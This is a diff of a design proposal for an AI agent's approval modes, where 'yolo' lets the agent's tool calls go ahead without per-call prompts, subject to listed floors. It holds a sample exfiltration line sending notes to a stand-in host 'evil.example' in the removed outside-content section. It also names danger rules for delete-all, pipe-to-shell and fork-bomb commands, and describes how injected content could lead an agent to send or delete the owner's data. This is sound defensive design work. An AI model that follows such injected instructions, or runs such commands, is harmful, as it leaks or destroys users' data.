@@ -1,148 +1,149 @@
 # Meshstead: approval modes (Ask, Yolo, later Auto)
 
-Status: proposal, 2026-11-16, for Jeff. Docs only. Checked against `origin/dev` 3c314fc. Reads with the scheduling
-design (`2026-11-16-scheduling-design.md` §7), the roadmap's §3a (who may approve) and the approval-clarity plan.
-Every call not marked **Jeff** is *Claude's call*. Open calls are marked **OWNER CALL (Jeff)**.
+Status: proposal, revised after Fable's review 1 (`2026-11-16-approval-modes-design-review-1.md`: 2 Critical, 10
+Important, 8 Minor) and Jeff's rulings. Docs only. Checked against `origin/dev` 3c314fc. Reads with the scheduling
+design §7 and the roadmap's §3a. Every call not marked **Decided (Jeff, 2026-11-16)** is *Claude's call*.
 
-**Jeff (2026-11-16):** "Per job. Also per chat. I should be able to /yolo and get fewer approval prompts.
-Eventually I want to have an auto-mode that determines risk per action."
+**Jeff:** "Per job. Also per chat. I should be able to /yolo and get fewer approval prompts. Eventually I want an
+auto-mode that determines risk per action." And: "Yolo should be yolo... I don't want to wake up and come back to
+a prompt when I expected something to be handled overnight."
 
-## 1. One primitive: an approval mode on a scope
+## 1. One primitive: a mode on a scope, read as a third cover
 
-A **scope** is a job, or one person in one chat thread. Its mode is one of three:
-- **Ask** is the default and today's behaviour.
-- **Yolo** allows every call the person could have approved on a card, except the floors (§3).
-- **Auto** is only a name for now. Later it is a per-action risk check in the same seam.
+A **scope** is a job, or one person in one chat thread. Its mode is **Ask** (the default and today's behaviour) or
+**Yolo**. **Auto** is a name only: later it would plug in at the same place, return Allow or Ask, and can only
+*remove* prompts. It sees only calls for which a tool returned a need, so it can never add one.
 
-**The seam.** One function decides every call: `Decide(call, context) → Allow(how) | Ask | Deny(why)`. It is the
-only place a mode is read. It sits where `ApprovalHandlers` already chooses between a cover and a card (about lines
-355-445 on `origin/dev`), and today's order stays:
-1. **Deny**, with no card to cover. Three kinds:
-   - the tool's own failure, such as a key in a URL (`WebFetchTool.KeyNeedAsync`);
-   - unchecked secret placeholders;
-   - the refusals: the agent was sent away, the room is gone, the speaker left, or the target is someone else's
-     (`Approvals.SomeoneElses`).
-2. **The existing covers, unchanged**: "allow for this turn" (`record.Allowances`) and standing rules
-   (`StandingRules.FindAsync`, named turns only). Each is re-checked: its giver must still be able to approve this
-   card now (`ApprovalAuthority.MayAllowForTurn` / `MayAlwaysAllow`).
-3. **New: the mode.** Ask puts the card. Yolo allows unless a floor applies, in which case it puts the card. Auto
-   would get Allow or Ask from its classifier, never a model-made Deny. A mode's grant goes through the same giver
-   re-check, with the mode's holder as the giver. So yolo never approves what its holder couldn't approve by hand.
+**Where yolo sits.** No refactor: yolo is a **third candidate in the existing `cover` expression** in
+`ToolApprovalNeededHandler` (`ApprovalHandlers.cs` 392-402). It comes after "allow for this turn" and the standing
+rule, with the same giver re-check and `SendGrantedAsync`. Everything above it is unchanged: the refusals (sent
+away, archived, gone, speaker left, someone else's target); calls with unchecked secret placeholders (carded, then
+declined at grant); the context check (`CannotRunHere`) and "not covered after all", which apply to yolo too; and a
+tool's own failure (a key in a URL), answered in `ExecuteToolHandler` before any approval message.
 
-**What an Auto classifier would get** (the classifier itself is not designed here):
-- the call;
-- the tool's declared risk: `ToolEffect`, `BringsOutsideContent`, `ProvidesAddresses` and the new `SendsOut` (§4);
-- the `Target`;
-- the audience;
-- whether the turn has read outside content (`ToolSends.ReadOutside`), and the turn's earlier steps.
+**Which mode a turn reads** is chosen by who started it (`InitiatedBy`), never by the speaker: a job turn reads
+only its job's mode, a person-started turn only that person's mode in that thread, so a chat's yolo never reaches a
+job turn posting there. Like standing rules, yolo applies to **named (Required) turns only**.
 
-It would return Allow or Ask, with a one-line reason.
+**The re-check and what the tool is sent.** A new `ApprovalAuthority.MayYolo(holder, …)` is `MayAllowForTurn`'s
+shape without the button: the card names a `TurnKey`, the holder is its asker, `For` says they may approve, **and**
+the target equals `Scope.Person(holder)` (explicit, because `For` lets the asker approve room and org cards). The grant sends the card's `TurnKey` as `ApprovedKey`, and
+`ExecuteToolHandler.KeyOf` gains `Yolo => need.TurnKey`; today it returns null for an unknown mode, which would
+refuse the call.
 
-**Audit, with no new log.** A covered call is written as today's covers are: `ApprovalRequested` then
-`ApprovalDecided` in one write (`ApprovalHandlers.cs:428-430`), with `By` = the holder and a new
-`ApprovalModes.Yolo`. The step record already keeps `ApprovedBy` and `ApprovedMode` (approval-clarity Task 1, on
-`origin/dev`). `PromptBuilder.ApprovalLine` gains one case, "Allowed by {name}'s yolo.", which the agent and the
-chat both see.
+`PromptBuilder.ApprovalLine` gains "Allowed by {name}'s yolo." Its default branch says "Approved by {name}.",
+which would tell the model a person pressed a button.
 
-## 2. Where a mode is set
+## 2. What yolo covers: one rule
 
-**A job.** See scheduling §7. The mode is set on the job's create or edit card, with a passkey step-up and an
-acknowledgement that names the job's tools and connections, because nobody watches a job run. Floors that apply only
-to jobs: a script-hash mismatch, no `job_manage`, and `JobsPaused` wins.
+Yolo answers a card **only when the need carries a `TurnKey` and its target is the holder's own (`Person(holder)`)**.
+A tool already says, per call, whether a look each time is required: it leaves `TurnKey` null. This rule
+replaces a list. Under it:
+- **Covered (Decided: "yolo should be yolo"):**
+  - *Sends.* `web_fetch`'s card for an address the turn composed has a `TurnKey` and target `Person(speaker)`.
+    Future mail and message send tools must set a `TurnKey` and a reason that names the recipient, to be covered.
+  - *Destructive calls on your own things*, such as clearing your own list.
+    **Assumed from Jeff's answer, confirm.**
+- **Never covered:**
+  - **Confirmations.** `job_manage`, whose need has no `TurnKey` and no `StandingKey` (scheduling §3), and the
+    skill-save card if the in-flight change makes it one. It must carry no `TurnKey`; **UNVERIFIED**, because I did
+    not find that branch.
+  - **Multi-danger commands.** They carry no key at all (`CommandRun.cs:111`).
+  - **The handler-made default destructive need**, which claims `Person(speaker)` without knowing the target
+    (`ExecuteToolHandler.cs:129-134`).
 
-**A chat.** It is per **person** per thread: `ThreadMode { ThreadId, Person, Mode, Since, LastActiveAt }`.
-- **How it is set.** There are no slash commands on `origin/dev` (the composer sends text as a message). The
-  smallest honest mechanism is two doors to one endpoint, `PUT /api/threads/{id}/approval-mode`:
-  - a **toggle in the chat header**;
-  - **`/yolo` and `/yolo off`**, caught by `Composer.vue` before sending and never posted as a message, so the
-    model never sees them.
+**A requirement on approval-clarity Task 2, which is not merged.** As planned, Task 2 deletes `list_clear`'s
+`TurnKey` along with its "for this reply" button. That would take destructive calls out of yolo, against Jeff's
+ruling. Instead `list_clear` keeps its `TurnKey` and drops only its `TurnLabel` (`MayAllowForTurn` also checks the
+label before offering the button); the default destructive need loses its keys as planned, so yolo never covers
+it; and an architecture test requires every `Destructive` tool to return its own need.
 
-  Only the signed-in person's own request sets it. **The model can never turn yolo on**: no tool or message text does.
-- **Visible at all times**: a header pill "Yolo: Jeff" for everyone in the room; one tap or `/yolo off` ends it.
-- **Raising it costs less than for a job,** because the person is present and watching each step.
-  **OWNER CALL (Jeff) 1:** recommend **no passkey step-up** for chat yolo. The first time, the person sees a
-  one-line acknowledgement: "Your agent will act on your own things in this chat without asking. Floors still
-  ask."
-- **How long it lasts.** **OWNER CALL (Jeff) 2:** recommend that it stays on until turned off, or until **8 hours**
-  pass with no message from that person in that chat. So it doesn't survive overnight, and the next day starts in
-  Ask.
+**The cost Jeff accepts knowingly** (feedback: the human is accountable): an agent that read untrusted content, in
+this turn or earlier through history, files or a job's shared chat, could be talked into sending (mail, messages,
+fetches) or deleting things on his own accounts. The acknowledgement says this in those words. Afterwards, each
+covered call shows a chip, "Allowed by Jeff's yolo", with the card's reason ("sent X to Y"). The chip comes from the
+step record (`ApprovedBy`/`ApprovedMode`, plus the request's `Reason`), so there is no second log. Nothing under
+`web/src` reads those fields today, so the chip is new web work.
 
-**Shared rooms.** Authority follows what the action acts on (roadmap §3a).
-- Jeff's yolo applies only to turns Jeff starts (speaker = Jeff).
-- Within those turns it covers only cards whose target is **Jeff's own**: `Person(Jeff)` or his own workspace.
-  - A room's or the org's things (a shared list, a room workspace) still put a card, to the asker or an admin in
-    the room as today. Those things belong to everyone in the room.
-  - A card that needs someone else's approval still goes to them.
-- Yolo never makes a guest's or another member's data reachable: reads still go through the one visibility rule,
-  and yolo touches approvals only.
+**`ReadOutside` is no longer an input to yolo.** It still drives the skill-save refusal (`SkillStore.cs:294`) and
+the `job_manage` create/update refusal (scheduling §3), and a job's `job_check` step sets it.
 
-**The org switch.** `ApprovalModesAllowed`, admin only, on by default. Off means every mode is read as Ask,
-immediately. That is the kill switch, and `JobsPaused` sits beside it for jobs.
+## 3. The floors (one list, one place)
 
-## 3. The floors (the one list)
+Yolo never covers these:
+1. **Other people's things:** a target that is another person's, a room's or the org's. Reads still pass the one
+   visibility rule; yolo touches approvals only.
+2. **Secrets:** a message or address holding a held secret or a known key shape is refused outright, whatever
+   the mode (`WebFetchTool.KeyNeedAsync` today; the connections design for messages). Unchecked placeholders are
+   declined at grant.
+3. **A need with no `TurnKey`** (§2).
+4. **Hardline danger rules: `danger:delete-all`, `danger:pipe-to-shell`, `danger:fork-bomb`. Decided (Jeff, keep).**
+   Fable proposed dropping them because today's sandbox has no network and every turn has an undo point. That is
+   temporary: dev workspaces give the sandbox network (on the roadmap), and an undo point can't reach a remote
+   effect.
+5. **Listening turns, a switched-off or unreadable org setting, and `JobsPaused`** for jobs.
 
-Yolo never covers these. Each still asks or is still refused:
-1. **Other people's things.** That means a target that isn't the holder's own: another person, a room or the org.
-   Other members' and guests' data stays behind the visibility rule.
-2. **Secrets.** A key going out fails outright, and so does a call with unchecked placeholders. There is no
-   secret-reveal path to cover.
-3. **A skill save after outside content.** On `origin/dev` this is a refusal, not a card (`SkillStore.cs:294`,
-   `SkillCopy.ReadOutside`), so no mode can reach it. Keep it that way.
-4. **Hardline patterns**, as Hermes blocks them even in yolo (`hermes-agent-loop-notes.md` ≈190). Here that means
-   three rules from the existing danger table, `delete-all`, `pipe-to-shell` and `fork-bomb`, plus any command with
-   two or more dangers (already "approve once only").
-5. **Sending out after outside content** (below).
-6. **Whatever the org switch turns off**, and `JobsPaused` for jobs.
+## 4. Chat yolo
 
-Everything else the holder owns is covered, destructive tools included. Clearing your own list, or deleting in your
-own workspace, is your own risk to take (feedback: the human is accountable).
+- **State lives on the thread's own stream:** `YoloTurnedOn { Person, Until }` and `YoloTurnedOff { Person, By }`,
+  projected on `ConversationThread` and read under the thread lock the handler already holds, at each call (never
+  pinned at turn start), so one tap ending it can't race a decision. A call already granted still runs.
+- **Duration: a fixed 8 hours from turn-on. Decided (Jeff).** `Until = now + 8 h`, computed when read, with no
+  timer and no idle tracking. `/yolo` again extends it.
+- **No passkey step-up; a first-time acknowledgement only. Decided (Jeff).** "First time" is kept on the person
+  (`YoloAcknowledgedAt`). Only members and admins may hold yolo, never guests.
+- **Visible.** A header pill reads "Yolo: Jeff, until 17:40" for everyone in the room. A chat line records each on
+  and off ("Jeff turned yolo on until 17:40"), and covered calls carry their chip.
+- **Two doors to one endpoint**, `PUT /api/threads/{id}/approval-mode` (PUT only: the cookie is `SameSite=Lax` with
+  no antiforgery, so it must never answer GET):
+  - a header toggle;
+  - `/yolo` and `/yolo off`, caught by `Composer.vue` when the whole trimmed text is exactly one of them. A failed
+    request is never sent as a message instead.
 
-## 4. Outside content
+  There are no slash commands on `origin/dev`. The server never reads message text for it; Telegram (S2) posts
+  `/yolo` as plain text, which does nothing. **The model can never set a mode:** no `ITool` writes it.
+- **Shared rooms** (roadmap §3a): Jeff's yolo covers only his own named turns and cards on his own things; a room's
+  or the org's card still goes to the asker or an admin, and one needing someone else's approval goes to them.
 
-A turn that has read a web page, a search or mail is where injected instructions live.
-- **Recommendation:** after outside content, yolo still covers calls on the holder's own things, but **not a call
-  that sends something out of the install**.
-- A need marks that with a new `SendsOut` flag. Today only `web_fetch`'s card for an address the turn composed
-  itself sets it. Later, a mail send to an address does too.
-- **Why:** sending out is the exfiltration path ("fetch `https://evil.example/?q=<your notes>`" must still ask),
-  while marking your own mail read is your own risk. Stopping everything would make job yolo useless for every
-  gated job, since a job's script output is outside content (scheduling §4).
-- **Cost:** a research-then-send turn asks once. **OWNER CALL (Jeff) 3:** confirm this narrower rule, rather than
-  turning yolo off for the whole turn after any outside read.
+## 5. Job yolo and the org switch
 
-## 5. Slices
+- **A job** (scheduling §7) sets its mode only on the Jobs page (`PUT /api/jobs/{id}/approval-mode`, with a passkey
+  step-up and the acknowledgement). It is read live from the `Job` at each call, and an update to the job's
+  instruction or check returns it to Ask.
+- **The org switch `YoloAllowed`** is admin only and **on by default. Decided (Jeff).**
+  - If it can't be read, the answer is Ask. It is read from the fresh org snapshot the handler already loads.
+  - Turning it off **ends existing yolos**. The org stores `YoloAllowedSince`, and a chat or job yolo begun before
+    it is void, so switching it back on revives nothing.
+  - A call already granted still runs.
 
-- **M0: the seam.** Move today's deny, cover and card steps into `Decide` with no behaviour change. The existing
-  approval and standing-rule tests are the proof. This is small, and both modes need it.
-- **M1: job yolo,** first thing in scheduling S2. It needs the passkey step-up endpoint, which is new on
-  `origin/dev`, and `ApprovalModes.Yolo`.
-- **M2: chat yolo.** It needs `ThreadMode`, the header toggle, `/yolo` in the composer, the 8-hour idle expiry, and
-  the org switch. There is no step-up if OWNER CALL 1 holds. It **can ship before M1**, because it doesn't need the
-  step-up or jobs.
-- **Later: Auto**, a classifier behind the same seam. M1 and M2 are independent once M0 exists.
+## 6. Slices
 
-## 6. Tests that must fail on the bug
+- **Y1: chat yolo.** The cover branch, `ApprovalModes.Yolo`, the `KeyOf` and `ApprovalLine` cases, the two events,
+  the pill, the chip and line, the composer words, `YoloAllowed`, and the Task 2 requirement above. It needs no
+  step-up and no jobs, so it **can ship first**.
+- **Y2: job yolo**, in scheduling S2. It adds the passkey step-up endpoint (new on `origin/dev`) and the Jobs-page
+  switch.
+- **Later: Auto**, at the same place.
 
-`yolo_never_covers_a_card_whose_target_is_another_persons_or_the_rooms` (shared room, two members);
-`a_covered_call_is_recorded_allowed_by_yolo_and_the_agent_is_told`;
-`after_outside_content_yolo_still_asks_for_a_composed_address_and_covers_a_list_add`; `the_model_cannot_set_a_mode`
-(no tool or message text changes `ThreadMode`); `turning_the_org_switch_off_reads_every_mode_as_ask_at_once`;
-`chat_yolo_lapses_after_eight_idle_hours` (the edge pinned by a pure test, Template note 44).
+**Tests that must fail on the bug:** `yolo_never_covers_a_card_whose_target_is_another_persons_or_the_rooms` (shared
+room, two members); `yolo_never_covers_a_job_change`; `yolo_never_covers_a_card_that_offers_no_turn_key`;
+`a_job_turn_ignores_its_chats_yolo`; `a_listening_turn_ignores_yolo`;
+`yolo_covers_a_composed_address_after_a_page_was_read_and_the_chip_names_it`;
+`posting_slash_yolo_as_a_message_changes_no_mode` (plus an architecture test that no `ITool` writes a mode);
+`turning_the_org_switch_off_voids_existing_yolos`; `chat_yolo_ends_eight_hours_after_turn_on` (edge pinned by a
+pure test, Template note 44).
 
 ## 7. Open, for Jeff
 
-1. Chat yolo without a passkey step-up, with a first-time acknowledgement (§2).
-2. Chat yolo lasts until turned off, or 8 idle hours; it never survives overnight (§2).
-3. After outside content, only sending out still asks (§4).
-4. Destructive tools on your own things are covered by yolo, and only the three hardline rules and multi-danger
-   commands always ask (§3). Is that the line, or should destructive tools always ask?
-5. The org switch defaults to **on**: admins can turn yolo off, but members may use it unless they do.
+1. Confirm that destructive calls on your own things are covered by yolo (§2, assumed from your answer).
+2. Tools an agent gains after a job's yolo was raised are covered without asking again; the acknowledgement says
+   so. Or should a yolo job return to Ask when its agent's tool list grows?
 
 ## 8. What can we delete?
 
-- **A separate "Run without asking" job setting.** It is the job's mode.
-- **A second audit log.** The step record already says who approved and how.
-- **Per-tool yolo lists and a rule matrix.** There is one mode per scope and one floor list.
-- **A chat command framework.** Two words are caught by the composer, and they call the same endpoint as the
-  toggle.
-- **Designing Auto now.** Only its inputs are named.
+- **The `Decide` refactor (M0).** Yolo is a third cover in the chain that exists.
+- **The `ReadOutside` input** and the "sending out after outside content" floor. Jeff covers sends knowingly.
+- **`ThreadMode` as a document, idle tracking and `LastActiveAt`.** Two events and one time replace them.
+- **The Auto input list.** Auto is a name until it has real requirements.
+- **The yolo switch on the job card.** The Jobs page and one endpoint shape for both scopes replace it.
+- **A second audit log, per-tool yolo lists, and a chat command framework.**
